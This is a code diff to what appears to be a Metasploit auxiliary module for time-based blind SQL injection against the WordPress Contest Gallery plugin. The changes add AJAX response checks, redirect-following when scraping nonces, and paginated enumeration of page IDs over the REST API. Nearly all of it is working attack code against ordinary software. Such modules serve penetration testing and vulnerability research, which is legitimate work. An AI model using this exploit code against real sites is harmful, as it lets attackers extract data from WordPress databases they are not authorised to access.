@@ -6,8 +6,8 @@
 class MetasploitModule < Msf::Auxiliary
   include Msf::Exploit::Remote::HTTP::Wordpress
   include Msf::Auxiliary::Scanner
-  include Msf::Auxiliary::Report
   include Msf::Exploit::SQLi
+  include Msf::Auxiliary::Report
 
   class ContestGalleryTimeBasedBlind < Msf::Exploit::SQLi::MySQLi::Common
     include ::Msf::Exploit::SQLi::TimeBasedBlindMixin
@@ -61,8 +61,8 @@ class MetasploitModule < Msf::Auxiliary
 
     register_options(
       [
-        OptInt.new('PAGE_ID_MIN', [true, 'Minimum page ID to probe for a Contest Gallery nonce when the REST API is unavailable', 1]),
-        OptInt.new('PAGE_ID_MAX', [true, 'Maximum page ID to probe for a Contest Gallery nonce when the REST API is unavailable', 50])
+        OptInt.new('PAGE_ID_MIN', [true, 'Minimum page ID to probe for a Contest Gallery nonce when REST-based page discovery does not find one', 1]),
+        OptInt.new('PAGE_ID_MAX', [true, 'Maximum page ID to probe for a Contest Gallery nonce when REST-based page discovery does not find one', 50])
       ]
     )
   end
@@ -136,6 +136,9 @@ class MetasploitModule < Msf::Auxiliary
         }
       }, 20)
       fail_with Failure::Unreachable, 'Connection failed' unless res
+      unless res.code == 200 && res.body&.include?('resendConfirmationMailSent')
+        fail_with Failure::UnexpectedReply, "Unexpected Contest Gallery AJAX response (HTTP #{res.code})"
+      end
     end
 
     unless @sqli.test_vulnerable
@@ -155,7 +158,12 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def find_nonce
-    res = send_request_cgi({ 'uri' => normalize_uri(target_uri.path) })
+    res = send_request_cgi!(
+      { 'uri' => normalize_uri(target_uri.path) },
+      20,
+      3,
+      redirect_policy: :same_origin
+    )
     if res&.body && (nonce = extract_nonce(res.body))
       home_page_id = res.body[/page-id-(\d+)/, 1]&.to_i || rest_page_ids.first || 1
       return [nonce, home_page_id]
@@ -178,10 +186,15 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def nonce_from_page(page_id)
-    res = send_request_cgi({
-      'uri' => normalize_uri(target_uri.path),
-      'vars_get' => { 'page_id' => page_id }
-    })
+    res = send_request_cgi!(
+      {
+        'uri' => normalize_uri(target_uri.path),
+        'vars_get' => { 'page_id' => page_id }
+      },
+      20,
+      3,
+      redirect_policy: :same_origin
+    )
     return unless res&.body
 
     extract_nonce(res.body)
@@ -193,14 +206,24 @@ class MetasploitModule < Msf::Auxiliary
       { 'rest_route' => '/wp/v2/pages', 'per_page' => 100, '_fields' => 'id', 'search' => 'cg_' },
       { 'rest_route' => '/wp/v2/pages', 'per_page' => 100, '_fields' => 'id' }
     ].each do |params|
-      res = send_request_cgi({
-        'uri' => normalize_uri(target_uri.path),
-        'vars_get' => params
-      })
-      next unless res&.code == 200 && res.body
+      page = 1
+      seen_ids = []
+      loop do
+        res = send_request_cgi({
+          'uri' => normalize_uri(target_uri.path),
+          'vars_get' => params.merge('page' => page)
+        })
+        break unless res&.code == 200 && res.body
 
-      ids |= res.body.scan(/"id"\s*:\s*(\d+)/).flatten.map(&:to_i)
-      break unless ids.empty?
+        page_ids = res.body.scan(/"id"\s*:\s*(\d+)/).flatten.map(&:to_i)
+        break if page_ids.empty? || (page_ids - seen_ids).empty?
+
+        seen_ids |= page_ids
+        ids |= page_ids
+        break if page_ids.length < params['per_page']
+
+        page += 1
+      end
     end
     ids
   end
